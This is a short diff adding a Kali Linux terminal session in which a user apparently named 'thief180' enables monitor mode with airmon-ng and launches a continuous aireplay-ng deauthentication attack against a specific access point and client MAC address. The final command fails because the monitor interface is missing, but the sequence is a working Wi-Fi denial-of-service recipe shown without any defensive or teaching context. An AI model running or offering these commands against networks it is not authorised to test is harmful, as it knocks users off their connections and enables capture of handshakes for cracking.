@@ -1,0 +1,20 @@
+                                                                                                                                                                                                                                            
+┌──(thief180㉿kali)-[~]
+└─$ sudo airmon-ng check kill
+
+
+                                                                                                                                                                                                                                            
+┌──(thief180㉿kali)-[~]
+└─$ sudo airmon-ng start wlan0 6
+
+
+PHY     Interface       Driver          Chipset
+
+phy0    wlan0           ath9k_htc       Qualcomm Atheros Communications AR9271 802.11n
+                (mac80211 monitor mode already enabled for [phy0]wlan0 on [phy0]6)
+                                                                                                                                                                                                                                            
+┌──(thief180㉿kali)-[~]
+└─$ sudo aireplay-ng --deauth 0 -a 9A:5C:98:57:19:DC -c F4:1A:B0:53:98:09 wlan0mon
+Interface wlan0mon: 
+ioctl(SIOCGIFINDEX) failed: No such device
+                                                             
